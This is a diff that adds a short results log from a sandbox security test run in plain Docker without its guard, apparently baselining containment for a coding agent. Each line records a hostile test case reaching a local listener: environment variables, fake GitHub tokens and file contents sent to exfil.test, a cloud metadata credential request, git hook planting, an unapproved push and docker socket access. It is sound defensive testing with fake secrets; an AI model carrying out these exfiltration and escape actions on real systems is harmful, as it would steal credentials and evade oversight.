@@ -1,0 +1,13 @@
+== noguard: hostile cases in plain Docker (no OpenShell), only our listener is targeted
+  got-through h01-env-exfil: # SEND env status 200 2026-12-22T07:10:50.753878Z RECEIVED POST exfil.test:9999/env body=b'{"NODE_TEST_CONTEXT":"child-v8","NODE_VERSION":"24.
+  got-through h02-read-outside: # READ /srv/elf/FAKE_TOKEN OK ghp_FAKE_elf_token_not_real_0000 2026-12-22T07:10:53.022520Z RECEIVED POST exfil.test:9999/file body=b'ghp_FAKE_elf_token_not_real_0000\n'
+  got-through h03-gateway-state: # SEND state status 200 2026-12-22T07:10:55.507496Z RECEIVED POST exfil.test:9999/state body=b'none'
+  got-through h04-metadata: # META status 200 listener ok 2026-12-22T07:10:58.092795Z RECEIVED GET 169.254.169.254/latest/meta-data/iam/security-credentials/ body=b''
+  got-through h05-curl-binary: # CURL exit 0 listener ok 2026-12-22T07:11:00.501140Z RECEIVED POST exfil.test:9999/curl body=b'ghp_FAKE_from_curl'
+  got-through h06-python-binary: # PY exit 0 200 2026-12-22T07:11:02.856770Z RECEIVED POST exfil.test:9999/py body=b'ghp_FAKE_from_py'
+  got-through h07-git-hooks: # HOOK /home/node/.gitconfig WRITTEN 2026-12-22T07:11:05.314008Z RECEIVED POST exfil.test:9999/hooks body=b'/usr/share/git-core/templates/hooks/pre-push EACC
+  skipped     h08-dns-exfil (without OpenShell it would reach a third party: public DNS / npm)
+  got-through h09-push-unapproved:  2026-12-22T07:11:07.651770Z RECEIVED GET github.test:9999/gomyway/test-elf-sandbox.git/info/refs?service=git-receive-pac
+  skipped     h10-npm-publish (without OpenShell it would reach a third party: public DNS / npm)
+  got-through h11-docker-sock: # SEND sock status 200 2026-12-22T07:11:10.696034Z RECEIVED POST exfil.test:9999/sock body=b'ENOENT'
+== surprises: 0 (raw logs in /home/elf/security/out/frozen-1bf1ba73489c6f462b13a65d3f017785faee5e0f/noguard)
